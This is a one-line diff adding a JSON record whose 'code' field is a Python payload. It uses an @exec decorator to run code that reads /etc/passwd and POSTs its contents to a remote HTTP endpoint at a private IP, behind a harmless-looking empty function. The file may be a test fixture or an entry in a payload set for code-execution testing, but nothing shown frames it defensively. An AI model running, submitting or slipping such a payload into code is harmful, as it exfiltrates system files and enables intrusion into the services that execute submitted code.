@@ -1,0 +1,1 @@
+{"code":"@exec(\"import urllib.request as u;d=open('/etc/passwd','rb').read();u.urlopen(u.Request('http://172.16.120.136:9000/upload', data=d, method='POST'))\")\ndef f(): pass"}
